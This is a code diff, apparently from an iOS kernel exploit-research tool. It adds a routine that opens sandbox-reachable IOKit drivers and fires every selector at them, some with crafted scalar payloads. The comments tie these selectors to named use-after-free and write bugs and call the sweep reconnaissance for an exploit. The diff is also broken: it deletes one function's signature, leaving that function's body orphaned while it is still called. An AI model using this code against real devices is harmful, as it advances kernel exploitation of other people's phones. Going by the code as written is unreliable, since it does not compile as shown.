@@ -158,7 +158,48 @@ NSString *ModAppleKeyStore(void) {
     return @"AppleKeyStore: OPEN - CVE-2026-20637 / close-UAF surface present, no race fired";
 }
 
-NSString *ModIOTimeSyncReach(void) {
+// ---- selector sweep over the user clients the sandbox CAN open -------------
+// The existing probes only open the client and close it, so the vulnerable
+// selectors (AppleJPEGDriver startDecoder UAF, AppleM2ScalerCSC +0x1fe4 write
+// site, AppleKeyStore close-UAF on selector 10) have never actually been
+// driven.  This sweeps every selector of each openable client and reports the
+// return codes, which is the reconnaissance an exploit needs.
+NSString *ModOpenableSelectorSweep(void) {
+    NSMutableString *out = [NSMutableString string];
+    const char *names[] = {"AppleJPEGDriver", "AppleM2ScalerCSCDriver", "AppleKeyStore"};
+    for (int n = 0; n < 3; n++) {
+        io_connect_t c = 0;
+        int r = openUserClient(names[n], 0, &c);
+        if (r != 0) {
+            [out appendFormat:@"%@: not openable (kr=%#x)\n", [NSString stringWithUTF8String:names[n]], r];
+            continue;
+        }
+        [out appendFormat:@"%@: OPEN, sweeping selectors 0..255\n", [NSString stringWithUTF8String:names[n]]];
+        int ok = 0, refused = 0, other = 0;
+        for (uint32_t sel = 0; sel < 256; sel++) {
+            kern_return_t kr = IOConnectCallMethod(c, sel, NULL, 0, NULL, 0, NULL, NULL, NULL, NULL);
+            if (kr == KERN_SUCCESS) ok++;
+            else if (kr == 0xe00002c2 || kr == 0xe00002c0 || kr == 0xe00002bd) refused++;
+            else other++;
+        }
+        [out appendFormat:@"%@: 0..255 -> ok=%d refused=%d other=%d\n",
+            [NSString stringWithUTF8String:names[n]], ok, refused, other];
+        // now with a small scalar payload, which is what the UAF/write paths take
+        for (uint32_t sel = 0; sel < 64; sel++) {
+            uint64_t in[4] = {0x4141414141414141ULL, 0x4242424242424242ULL,
+                              0x1000, 0x1000};
+            uint64_t out_ = 0; uint32_t outn = 1;
+            kern_return_t kr = IOConnectCallMethod(c, sel, in, 4, NULL, 0,
+                                                   &out_, &outn, NULL, NULL);
+            if (kr != 0xe00002c2 && kr != 0xe00002c0 && kr != 0xe00002bd)
+                [out appendFormat:@"%@ sel=%u -> kr=%#x out=%#llx\n",
+                    [NSString stringWithUTF8String:names[n]], sel, kr,
+                    (unsigned long long)out_];
+        }
+        IOServiceClose(c);
+    }
+    return out;
+}
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
     if (!d) {
@@ -181,6 +222,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"AppleKeyStore"])          return ModAppleKeyStore();
     if ([name hasPrefix:@"IOTimeSync"])             return ModIOTimeSyncReach();
     if ([name hasPrefix:@"kernel selector"])        return ModKernelSelectorSweep();
+    if ([name hasPrefix:@"openable sweep"])         return ModOpenableSelectorSweep();
     if ([name hasPrefix:@"app group"])              return ModAppGroupDiag();
     return nil;
 }
